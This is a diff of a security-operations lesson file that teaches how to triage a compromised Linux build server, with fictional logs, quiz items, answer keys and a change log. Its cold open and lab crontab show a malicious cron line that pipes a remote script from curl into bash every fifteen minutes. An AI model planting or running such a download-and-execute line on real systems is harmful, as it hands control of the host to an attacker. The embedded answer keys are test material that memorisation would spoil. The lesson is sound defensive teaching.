@@ -5,7 +5,7 @@
  "tier": "soc100",
  "week": 2,
  "title": "Linux in One Sitting",
- "tenant": "Apex Software Development Group",
+ "tenant": "Metropolitan Research University",
  "mentor": "Communications Coach (Collaborative Coach persona)",
  "attack": [
   "T1053.003",
@@ -16,7 +16,7 @@
  "read": [
   {
    "h": "Cold open",
-   "md": "A developer's build server at Apex has been \"slow\" for a week. Ops blamed the nightly builds. The actual cause, sitting in plain sight in `crontab -l` output nobody ran:\n\n```\n*/15 * * * * curl -s http://185.156.x.x/k.sh | bash > /dev/null 2>&1\n```\n\nEvery fifteen minutes, for nine days, the server politely re-downloaded and executed its own compromise. Linux intrusions are rarely subtle. They are just unwatched."
+   "md": "A build server at Metropolitan has been \"slow\" for a week. Ops blamed the nightly builds. The actual cause, sitting in plain sight in `crontab -l` output nobody ran:\n\n```\n*/15 * * * * curl -s http://185.156.x.x/k.sh | bash > /dev/null 2>&1\n```\n\nEvery fifteen minutes, for nine days, the server politely re-downloaded and executed its own compromise. Linux intrusions are rarely subtle. They are just unwatched."
   },
   {
    "h": "Why this matters",
@@ -24,11 +24,11 @@
   },
   {
    "h": "Concepts",
-   "md": "**Authentication:** `/var/log/auth.log` (Debian) or `/var/log/secure` (RHEL). SSH accepts/failures, sudo usage, user/group changes. The three lines to recognise instantly:\n\n```\nAccepted publickey for deploy from 10.4.2.17\nFailed password for invalid user admin from 45.95.x.x (× 3,000 = brute force)\nsession opened for user root by (uid=0)\n```\n\n**Persistence, in order of attacker popularity:**\n\n| Mechanism | Where to look |\n|---|---|\n| Cron | `/etc/crontab`, `/etc/cron.d/`, `/var/spool/cron/crontabs/<user>` |\n| Systemd units & timers | `/etc/systemd/system/`, `~/.config/systemd/user/` |\n| SSH authorized_keys | `~/.ssh/authorized_keys`: an added key is a durable backdoor (T1098.004) |\n| Shell init | `~/.bashrc`, `~/.profile`, `/etc/profile.d/` |\n| New/modified binaries in PATH | `/usr/local/bin`, `/tmp`, `/dev/shm` (execution from the last two is rare, and worth explaining) |\n\n**Execution history:** `~/.bash_history` (trivially deleted: a missing `.bash_history` on an active account is an anomaly to explain), `auditd` execve records, and process accounting if enabled.\n\n**/proc is live truth.** `/proc/<pid>/exe` (real binary, even if deleted on disk), `/proc/<pid>/cmdline`, `/proc/<pid>/cwd`, `/proc/net/tcp`. A process whose exe is `(deleted)` and whose cwd is `/tmp` is nearly always hostile.\n\n**Privilege:** sudo events in auth.log; setuid binaries (`find / -perm -4000`); new UID-0 accounts in `/etc/passwd`."
+   "md": "**Authentication:** `/var/log/auth.log` (Debian) or `/var/log/secure` (RHEL). SSH accepts/failures, sudo usage, user/group changes. The three lines to recognise instantly:\n\n```\nAccepted publickey for deploy from 10.35.30.17\nFailed password for invalid user admin from 45.95.x.x (× 3,000 = brute force)\nsession opened for user root by (uid=0)\n```\n\n**Persistence, in order of attacker popularity:**\n\n| Mechanism | Where to look |\n|---|---|\n| Cron | `/etc/crontab`, `/etc/cron.d/`, `/var/spool/cron/crontabs/<user>` |\n| Systemd units & timers | `/etc/systemd/system/`, `~/.config/systemd/user/` |\n| SSH authorized_keys | `~/.ssh/authorized_keys`: an added key is a durable backdoor (T1098.004) |\n| Shell init | `~/.bashrc`, `~/.profile`, `/etc/profile.d/` |\n| New/modified binaries in PATH | `/usr/local/bin`, `/tmp`, `/dev/shm` (execution from the last two is rare, and worth explaining) |\n\n**Execution history:** `~/.bash_history` (trivially deleted: a missing `.bash_history` on an active account is an anomaly to explain), `auditd` execve records, and process accounting if enabled.\n\n**/proc is live truth.** `/proc/<pid>/exe` (real binary, even if deleted on disk), `/proc/<pid>/cmdline`, `/proc/<pid>/cwd`, `/proc/net/tcp`. A process whose exe is `(deleted)` and whose cwd is `/tmp` is nearly always hostile.\n\n**Privilege:** sudo events in auth.log; setuid binaries (`find / -perm -4000`); new UID-0 accounts in `/etc/passwd`."
   },
   {
    "h": "Worked example",
-   "md": "Triaging the Apex box in six commands:\n\n```bash\nlast -20 # who logged in, from where\ngrep -c \"Failed password\" auth.log # brute-force pressure\ncrontab -l; ls /etc/cron.d/ # cron persistence → finds k.sh line\ncat ~/.ssh/authorized_keys # extra key present? → one unknown key\nls -la /tmp /dev/shm # staging dirs → /tmp/.X11/ kworker\nps auxf | less # tree view → 'kworker' owned by user 'deploy', 380% CPU\n```\n\nFindings compose the story: brute-forced or key-planted access → cron persistence → cryptominer disguised as a kernel thread name (`kworker` is a kernel process; kernel threads never appear as user-owned binaries in `/tmp`)."
+   "md": "Triaging the Metropolitan box in six commands:\n\n```bash\nlast -20 # who logged in, from where\ngrep -c \"Failed password\" auth.log # brute-force pressure\ncrontab -l; ls /etc/cron.d/ # cron persistence → finds k.sh line\ncat ~/.ssh/authorized_keys # extra key present? → one unknown key\nls -la /tmp /dev/shm # staging dirs → /tmp/.X11/ kworker\nps auxf | less # tree view → 'kworker' owned by user 'deploy', 380% CPU\n```\n\nFindings compose the story: brute-forced or key-planted access → cron persistence → cryptominer disguised as a kernel thread name (`kworker` is a kernel process; kernel threads never appear as user-owned binaries in `/tmp`)."
   },
   {
    "h": "Common failure modes",
@@ -44,13 +44,13 @@
   }
  ],
  "task": {
-  "title": "Find how the attacker got into the Apex build server and stayed",
-  "obj": "Both ways the attacker kept access to the Apex build server are found and described, the way in is proved from the logs, and the entry is written as one five-element sentence.",
+  "title": "Find how the attacker got into the build server and stayed",
+  "obj": "Both ways the attacker kept access to the Metropolitan build server are found and described, the way in is proved from the logs, and the entry is written as one five-element sentence.",
   "owner": "Incident Responder",
   "hrs": 1.25,
   "skill": "Triaging a compromised Linux host: checking the persistence locations and reading auth.log for initial access.",
   "card": {
-   "do": "You get the file bundle from the Apex Software Development Group build server. You will find the two ways the attacker kept access and describe the scheduled one. Then you will work out how they first got in, pick the evidence that proves it, and write the entry event as a sentence.",
+   "do": "You get the file bundle from the Metropolitan Research University build server. You will find the two ways the attacker kept access and describe the scheduled one. Then you will work out how they first got in, pick the evidence that proves it, and write the entry event as a sentence.",
    "read": "Concepts (authentication, the persistence table, /proc), the Worked example and Common failure modes. In the lab: the crontab, /etc/cron.d/, the systemd listing, authorized_keys with the key register, the ps and /proc extracts, and the auth.log extract.",
    "deliver": "A short findings note: the two persistence mechanisms, the way in with its evidence, and the entry event in five-element form."
   },
@@ -87,7 +87,7 @@
   "msg": {
    "at": 3,
    "role": "Client IT Manager",
-   "text": "Apex IT here. Thanks for the quick find. Ops has removed that cron line and killed the busy program, and the CPU is back to normal. The developers need the server for tonight's build. Are we fine to call it clean and close this today?",
+   "text": "Metropolitan IT here. Thanks for the quick find. Ops has removed that cron line and killed the busy program, and the CPU is back to normal. The developers need the server for tonight's build. Are we fine to call it clean and close this today?",
    "opt": [
     "Yes. The job and the program are gone and the load is normal, so the server can go back into use tonight.",
     "Almost. Restart the server so nothing is left running in memory, then it is clean and can be closed today.",
@@ -107,8 +107,8 @@
  "lab": {
   "id": "V0-L4",
   "title": "Lab 0.4: find how they got in and how they stayed",
-  "brief": "You get the file bundle from the Apex build server. You will find the two ways the attacker kept access, work out how they first got in, and write the entry event as a five-element sentence.",
-  "dataset": "Written for the platform: the apex-buildserver file bundle (auth.log, crontabs, authorized_keys, ps output, /proc extracts), Tier 0",
+  "brief": "You get the file bundle from the Metropolitan build server. You will find the two ways the attacker kept access, work out how they first got in, and write the entry event as a five-element sentence.",
+  "dataset": "Written for the platform: the waw-build-01 file bundle (auth.log, crontabs, authorized_keys, ps output, /proc extracts), Tier 0",
   "artifact": "A short findings note in the five-element form",
   "rubric": [
    [
@@ -133,7 +133,7 @@
     "data": [
      {
       "type": "text",
-      "title": "The apex-buildserver bundle",
+      "title": "The waw-build-01 bundle",
       "md": "The bundle holds an auth.log extract, the deploy user's crontab, the contents of /etc/cron.d/, a listing of /etc/systemd/system/, the deploy user's authorized_keys with its modification time, a `ps` extract and two /proc entries. All times are server time, which is UTC. The server has been \"slow\" for a week."
      }
     ],
@@ -240,8 +240,8 @@
       "q": "Practise on another server's bundle note. Type two facts from it as the note gives them.",
       "data": {
        "type": "text",
-       "title": "The cloudhost-web bundle",
-       "md": "The bundle holds a `last` listing, the www-data user's crontab, the contents of /etc/cron.hourly/ and a listing of /home/ops/.ssh/. All times are server time, which is Philippine time. The server has been \"flapping\" for three days."
+       "title": "The web-02 bundle",
+       "md": "The bundle holds a `last` listing, the www-data user's crontab, the contents of /etc/cron.hourly/ and a listing of /home/ops/.ssh/. All times are server time, which is local time. The server has been \"flapping\" for three days."
       },
       "fields": [
        {
@@ -278,7 +278,7 @@
       "title": "crontab -l -u deploy",
       "lines": [
        "# m h dom mon dow command",
-       "17 1 * * * /opt/apex/bin/prune-build-cache.sh",
+       "17 1 * * * /opt/build/bin/prune-build-cache.sh",
        "*/15 * * * * curl -s http://198.51.100.23/k.sh | bash > /dev/null 2>&1"
       ]
      },
@@ -286,8 +286,8 @@
       "type": "log",
       "title": "/etc/cron.d/ (file names and contents)",
       "lines": [
-       "== /etc/cron.d/logrotate-apex ==",
-       "17 3 * * 0 root /usr/sbin/logrotate /etc/logrotate.d/apex-build",
+       "== /etc/cron.d/logrotate-build ==",
+       "17 3 * * 0 root /usr/sbin/logrotate /etc/logrotate.d/build-server",
        "== /etc/cron.d/sysstat ==",
        "5-55/10 * * * * root command -v debian-sa1 > /dev/null && debian-sa1 1 1"
       ]
@@ -296,11 +296,11 @@
       "type": "log",
       "title": "ls /etc/systemd/system/ and the timer",
       "lines": [
-       "apex-nightly-build.service  apex-nightly-build.timer  build-agent.service",
-       "== apex-nightly-build.timer ==",
+       "nightly-build.service  nightly-build.timer  build-agent.service",
+       "== nightly-build.timer ==",
        "[Timer]",
        "OnCalendar=*-*-* 01:30:00",
-       "Unit=apex-nightly-build.service"
+       "Unit=nightly-build.service"
       ]
      },
      {
@@ -308,14 +308,14 @@
       "title": "/home/deploy/.ssh/authorized_keys",
       "lines": [
        "-rw------- 1 deploy deploy 743 2026-07-20 04:03:17.000000000 +0000 /home/deploy/.ssh/authorized_keys",
-       "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJ4xq0f...Qw build-ci@apex",
+       "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJ4xq0f...Qw build-ci@metropolitan",
        "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQC8vN2...Zk9 ops@mail"
       ]
      },
      {
       "type": "text",
       "title": "Key register",
-      "md": "The only key approved for the deploy account is the one commented build-ci@apex. It belongs to the CI runner, which connects from 10.4.2.17."
+      "md": "The only key approved for the deploy account is the one commented build-ci@metropolitan. It belongs to the CI runner, which connects from 10.35.30.17."
      },
      {
       "type": "table",
@@ -369,17 +369,17 @@
     ],
     "opt": [
      "The */15 entry in deploy's crontab",
-     "The logrotate-apex file in /etc/cron.d/",
+     "The logrotate-build file in /etc/cron.d/",
      "The second key in deploy's authorized_keys",
-     "The apex-nightly-build timer",
+     "The nightly-build timer",
      "The process running from /tmp/.X11",
-     "The build-ci@apex key"
+     "The build-ci@metropolitan key"
     ],
     "ans": [
      0,
      2
     ],
-    "why": "The crontab line re-runs a downloaded script every 15 minutes, and the ops@mail key is not the approved build-ci@apex key, so it is a planted backdoor. The /etc/cron.d files and the nightly timer are ordinary jobs. The process in /tmp is tempting, because the chapter lists /tmp as a place to look, but it is what the persistence launches, not a way back in: /proc shows its file is already deleted from disk, so once it is killed nothing there can start it again.",
+    "why": "The crontab line re-runs a downloaded script every 15 minutes, and the ops@mail key is not the approved build-ci@metropolitan key, so it is a planted backdoor. The /etc/cron.d files and the nightly timer are ordinary jobs. The process in /tmp is tempting, because the chapter lists /tmp as a place to look, but it is what the persistence launches, not a way back in: /proc shows its file is already deleted from disk, so once it is killed nothing there can start it again.",
     "o": "Done when: your ticks are the things that would bring the attacker back.",
     "help": {
      "why": "Killing what is running fixes nothing if something will start it again. Every way back in has to be found before the host is cleaned.",
@@ -469,7 +469,7 @@
       "title": "crontab -l -u deploy",
       "lines": [
        "# m h dom mon dow command",
-       "17 1 * * * /opt/apex/bin/prune-build-cache.sh",
+       "17 1 * * * /opt/build/bin/prune-build-cache.sh",
        "*/15 * * * * curl -s http://198.51.100.23/k.sh | bash > /dev/null 2>&1"
       ]
      }
@@ -601,16 +601,16 @@
       "type": "log",
       "title": "auth.log (extract)",
       "lines": [
-       "Jul 18 09:02:17 apex-buildserver sshd[18211]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
-       "Jul 20 02:41:07 apex-buildserver sshd[21044]: Failed password for invalid user admin from 203.0.113.45 port 41120 ssh2",
-       "Jul 20 02:41:09 apex-buildserver sshd[21047]: Failed password for invalid user test from 203.0.113.45 port 41122 ssh2",
-       "Jul 20 02:41:12 apex-buildserver sshd[21051]: Failed password for invalid user ubuntu from 203.0.113.45 port 41126 ssh2",
+       "Jul 18 09:02:17 waw-build-01 sshd[18211]: Accepted publickey for deploy from 10.35.30.17 port 55110 ssh2",
+       "Jul 20 02:41:07 waw-build-01 sshd[21044]: Failed password for invalid user admin from 203.0.113.45 port 41120 ssh2",
+       "Jul 20 02:41:09 waw-build-01 sshd[21047]: Failed password for invalid user test from 203.0.113.45 port 41122 ssh2",
+       "Jul 20 02:41:12 waw-build-01 sshd[21051]: Failed password for invalid user ubuntu from 203.0.113.45 port 41126 ssh2",
        "[... about 3,000 further Failed password lines from 203.0.113.45 between 02:41 and 03:58, for admin, test, ubuntu, root and deploy ...]",
-       "Jul 20 03:58:29 apex-buildserver sshd[24391]: Failed password for deploy from 203.0.113.45 port 52316 ssh2",
-       "Jul 20 03:58:33 apex-buildserver sshd[24398]: Failed password for deploy from 203.0.113.45 port 52318 ssh2",
-       "Jul 20 03:58:36 apex-buildserver sshd[24410]: Accepted password for deploy from 203.0.113.45 port 52322 ssh2",
-       "Jul 20 03:58:36 apex-buildserver sshd[24410]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)",
-       "Jul 21 11:20:05 apex-buildserver sshd[27733]: Accepted publickey for deploy from 203.0.113.45 port 60218 ssh2"
+       "Jul 20 03:58:29 waw-build-01 sshd[24391]: Failed password for deploy from 203.0.113.45 port 52316 ssh2",
+       "Jul 20 03:58:33 waw-build-01 sshd[24398]: Failed password for deploy from 203.0.113.45 port 52318 ssh2",
+       "Jul 20 03:58:36 waw-build-01 sshd[24410]: Accepted password for deploy from 203.0.113.45 port 52322 ssh2",
+       "Jul 20 03:58:36 waw-build-01 sshd[24410]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)",
+       "Jul 21 11:20:05 waw-build-01 sshd[27733]: Accepted publickey for deploy from 203.0.113.45 port 60218 ssh2"
       ]
      },
      {
@@ -618,20 +618,20 @@
       "title": "/home/deploy/.ssh/authorized_keys",
       "lines": [
        "-rw------- 1 deploy deploy 743 2026-07-20 04:03:17.000000000 +0000 /home/deploy/.ssh/authorized_keys",
-       "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJ4xq0f...Qw build-ci@apex",
+       "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJ4xq0f...Qw build-ci@metropolitan",
        "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQC8vN2...Zk9 ops@mail"
       ]
      },
      {
       "type": "text",
       "title": "Key register",
-      "md": "The only key approved for the deploy account is the one commented build-ci@apex. It belongs to the CI runner, which connects from 10.4.2.17."
+      "md": "The only key approved for the deploy account is the one commented build-ci@metropolitan. It belongs to the CI runner, which connects from 10.35.30.17."
      }
     ],
     "opt": [
      "They guessed the deploy account's password",
      "They planted a key and logged in with it",
-     "They stole the legitimate build-ci@apex key from 10.4.2.17",
+     "They stole the legitimate build-ci@metropolitan key from 10.35.30.17",
      "They exploited the build agent service"
     ],
     "ans": 0,
@@ -745,16 +745,16 @@
       "type": "log",
       "title": "auth.log (extract)",
       "lines": [
-       "Jul 18 09:02:17 apex-buildserver sshd[18211]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
-       "Jul 20 02:41:07 apex-buildserver sshd[21044]: Failed password for invalid user admin from 203.0.113.45 port 41120 ssh2",
-       "Jul 20 02:41:09 apex-buildserver sshd[21047]: Failed password for invalid user test from 203.0.113.45 port 41122 ssh2",
-       "Jul 20 02:41:12 apex-buildserver sshd[21051]: Failed password for invalid user ubuntu from 203.0.113.45 port 41126 ssh2",
+       "Jul 18 09:02:17 waw-build-01 sshd[18211]: Accepted publickey for deploy from 10.35.30.17 port 55110 ssh2",
+       "Jul 20 02:41:07 waw-build-01 sshd[21044]: Failed password for invalid user admin from 203.0.113.45 port 41120 ssh2",
+       "Jul 20 02:41:09 waw-build-01 sshd[21047]: Failed password for invalid user test from 203.0.113.45 port 41122 ssh2",
+       "Jul 20 02:41:12 waw-build-01 sshd[21051]: Failed password for invalid user ubuntu from 203.0.113.45 port 41126 ssh2",
        "[... about 3,000 further Failed password lines from 203.0.113.45 between 02:41 and 03:58, for admin, test, ubuntu, root and deploy ...]",
-       "Jul 20 03:58:29 apex-buildserver sshd[24391]: Failed password for deploy from 203.0.113.45 port 52316 ssh2",
-       "Jul 20 03:58:33 apex-buildserver sshd[24398]: Failed password for deploy from 203.0.113.45 port 52318 ssh2",
-       "Jul 20 03:58:36 apex-buildserver sshd[24410]: Accepted password for deploy from 203.0.113.45 port 52322 ssh2",
-       "Jul 20 03:58:36 apex-buildserver sshd[24410]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)",
-       "Jul 21 11:20:05 apex-buildserver sshd[27733]: Accepted publickey for deploy from 203.0.113.45 port 60218 ssh2"
+       "Jul 20 03:58:29 waw-build-01 sshd[24391]: Failed password for deploy from 203.0.113.45 port 52316 ssh2",
+       "Jul 20 03:58:33 waw-build-01 sshd[24398]: Failed password for deploy from 203.0.113.45 port 52318 ssh2",
+       "Jul 20 03:58:36 waw-build-01 sshd[24410]: Accepted password for deploy from 203.0.113.45 port 52322 ssh2",
+       "Jul 20 03:58:36 waw-build-01 sshd[24410]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)",
+       "Jul 21 11:20:05 waw-build-01 sshd[27733]: Accepted publickey for deploy from 203.0.113.45 port 60218 ssh2"
       ]
      },
      {
@@ -762,20 +762,20 @@
       "title": "/home/deploy/.ssh/authorized_keys",
       "lines": [
        "-rw------- 1 deploy deploy 743 2026-07-20 04:03:17.000000000 +0000 /home/deploy/.ssh/authorized_keys",
-       "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJ4xq0f...Qw build-ci@apex",
+       "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJ4xq0f...Qw build-ci@metropolitan",
        "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQC8vN2...Zk9 ops@mail"
       ]
      },
      {
       "type": "text",
       "title": "Key register",
-      "md": "The only key approved for the deploy account is the one commented build-ci@apex. It belongs to the CI runner, which connects from 10.4.2.17."
+      "md": "The only key approved for the deploy account is the one commented build-ci@metropolitan. It belongs to the CI runner, which connects from 10.35.30.17."
      }
     ],
     "opt": [
      "Thousands of failed passwords from 203.0.113.45, then 'Accepted password for deploy' from it at 03:58:36",
      "authorized_keys was last changed at 04:03:17, after the password logon at 03:58:36 from that address",
-     "A key logon for deploy from 10.4.2.17 on 18 July, two days before the failed passwords began",
+     "A key logon for deploy from 10.35.30.17 on 18 July, two days before the failed passwords began",
      "The */15 entry in deploy's crontab that downloads k.sh and runs it every quarter of an hour",
      "A key logon for deploy from 203.0.113.45 on 21 July at 11:20:05, the day after the password logon",
      "The process running from /tmp/.X11 that was found on the server during the sweep of its processes"
@@ -878,16 +878,16 @@
       "type": "log",
       "title": "auth.log (extract)",
       "lines": [
-       "Jul 18 09:02:17 apex-buildserver sshd[18211]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
-       "Jul 20 02:41:07 apex-buildserver sshd[21044]: Failed password for invalid user admin from 203.0.113.45 port 41120 ssh2",
-       "Jul 20 02:41:09 apex-buildserver sshd[21047]: Failed password for invalid user test from 203.0.113.45 port 41122 ssh2",
-       "Jul 20 02:41:12 apex-buildserver sshd[21051]: Failed password for invalid user ubuntu from 203.0.113.45 port 41126 ssh2",
+       "Jul 18 09:02:17 waw-build-01 sshd[18211]: Accepted publickey for deploy from 10.35.30.17 port 55110 ssh2",
+       "Jul 20 02:41:07 waw-build-01 sshd[21044]: Failed password for invalid user admin from 203.0.113.45 port 41120 ssh2",
+       "Jul 20 02:41:09 waw-build-01 sshd[21047]: Failed password for invalid user test from 203.0.113.45 port 41122 ssh2",
+       "Jul 20 02:41:12 waw-build-01 sshd[21051]: Failed password for invalid user ubuntu from 203.0.113.45 port 41126 ssh2",
        "[... about 3,000 further Failed password lines from 203.0.113.45 between 02:41 and 03:58, for admin, test, ubuntu, root and deploy ...]",
-       "Jul 20 03:58:29 apex-buildserver sshd[24391]: Failed password for deploy from 203.0.113.45 port 52316 ssh2",
-       "Jul 20 03:58:33 apex-buildserver sshd[24398]: Failed password for deploy from 203.0.113.45 port 52318 ssh2",
-       "Jul 20 03:58:36 apex-buildserver sshd[24410]: Accepted password for deploy from 203.0.113.45 port 52322 ssh2",
-       "Jul 20 03:58:36 apex-buildserver sshd[24410]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)",
-       "Jul 21 11:20:05 apex-buildserver sshd[27733]: Accepted publickey for deploy from 203.0.113.45 port 60218 ssh2"
+       "Jul 20 03:58:29 waw-build-01 sshd[24391]: Failed password for deploy from 203.0.113.45 port 52316 ssh2",
+       "Jul 20 03:58:33 waw-build-01 sshd[24398]: Failed password for deploy from 203.0.113.45 port 52318 ssh2",
+       "Jul 20 03:58:36 waw-build-01 sshd[24410]: Accepted password for deploy from 203.0.113.45 port 52322 ssh2",
+       "Jul 20 03:58:36 waw-build-01 sshd[24410]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)",
+       "Jul 21 11:20:05 waw-build-01 sshd[27733]: Accepted publickey for deploy from 203.0.113.45 port 60218 ssh2"
       ]
      }
     ],
@@ -939,14 +939,14 @@
      },
      {
       "label": "Object: host",
-      "ans": "apex-buildserver",
+      "ans": "waw-build-01",
       "accept": [
-       "apex buildserver",
-       "the apex-buildserver",
-       "host apex-buildserver",
-       "apex-buildserver host",
-       "apex-buildserver (sshd)",
-       "apex-buildserver sshd"
+       "waw build 01",
+       "the waw-build-01",
+       "host waw-build-01",
+       "waw-build-01 host",
+       "waw-build-01 (sshd)",
+       "waw-build-01 sshd"
       ]
      },
      {
@@ -969,7 +969,7 @@
       ]
      }
     ],
-    "why": "The line 'Jul 20 03:58:36 apex-buildserver sshd[24410]: Accepted password for deploy from 203.0.113.45' gives all five: when, who, what (a password logon), to what and whether it worked. The entry is the one that succeeded after the failures. The lines at 03:58:29 and 03:58:33 are tempting because they are the same account and address, but they say Failed. The 18 July line is the CI runner's normal key logon.",
+    "why": "The line 'Jul 20 03:58:36 waw-build-01 sshd[24410]: Accepted password for deploy from 203.0.113.45' gives all five: when, who, what (a password logon), to what and whether it worked. The entry is the one that succeeded after the failures. The lines at 03:58:29 and 03:58:33 are tempting because they are the same account and address, but they say Failed. The 18 July line is the CI runner's normal key logon.",
     "o": "Done when: the five boxes together read as one sentence: when, who, from where, to what, and whether it worked.",
     "help": {
      "why": "The sentence form from T1.2 makes a finding portable. Anyone can read it without opening the log.",
@@ -1067,7 +1067,8 @@
   "Round 3 fixes after the batch 2 verifier (22 Dec 2026): guide content only. Step 5's practice first line shortened to fit a phone; step 6's practice lines shortened, with the host in the title. No question, option, key or points changed.",
   "Final pass on V0-C04 (23 Dec 2026): guide content only. Step 2 job, where card, example, you card and hint no longer give the test that separates the right ticks (what a line runs, the register, ordinary jobs and results); step 3 where, example and you cards no longer say where each box's value sits; step 4 job, cards and hints no longer give the order-of-events test, the approved list or the bracket line's count; step 5 reading card replaced by a read-every-line card, and the practice swaps its persistence decoy (a cron file) for a transfer and moves the right ticks; step 6 you card and hint no longer describe the entry line; step 1 do card no longer lists the three facts. No question, option, key, points, step id or order changed. Specialist review lists no error for V0-C04. Written by the platform; not reviewed by a practising SOC analyst.",
   "Repair round for V0-C04 (23 Dec 2026): the reading no longer says nothing legitimate executes from /tmp or /dev/shm (now rare, and worth explaining) or that a missing .bash_history is evidence of deletion (now an anomaly to explain), in the Concepts table, failure mode 2 and the recap. The done-when lines of steps 2 and 4 now state the outcome only. The where cards of steps 3 and 6 no longer point at the block title or at where each value sits in a line. The six options of step 5 were reworded to 91 to 104 characters, with no new fact beyond the dates already in the log, so the two right ticks no longer stand out by length; the key is unchanged. No step id, order, kind, points or count changed. Written by the platform; not reviewed by a practising SOC analyst.",
-  "Upgrade of 24 December 2026: a diagram, and a timeline of the guessing and the first logon shown after step 4 is answered. Written by the platform; not reviewed by a practising SOC analyst."
+  "Upgrade of 24 December 2026: a diagram, and a timeline of the guessing and the first logon shown after step 4 is answered. Written by the platform; not reviewed by a practising SOC analyst.",
+  "Moved to the learner's own education client (24 Dec 2026): the case now sits at Metropolitan Research University, with a term file for LearnTech Educational Solutions. The build server is waw-build-01, the CI runner's address is in the client's own range (10.35.30.17) and the approved key is build-ci@metropolitan. The ordinary jobs lost the company from their names (nightly-build, logrotate-build, /opt/build/bin). Step 1's practice no longer names a hosting company or a country's time. No question, option order, key, points or time changed."
  ],
  "diagram": {
   "title": "Following an intruder on Linux",
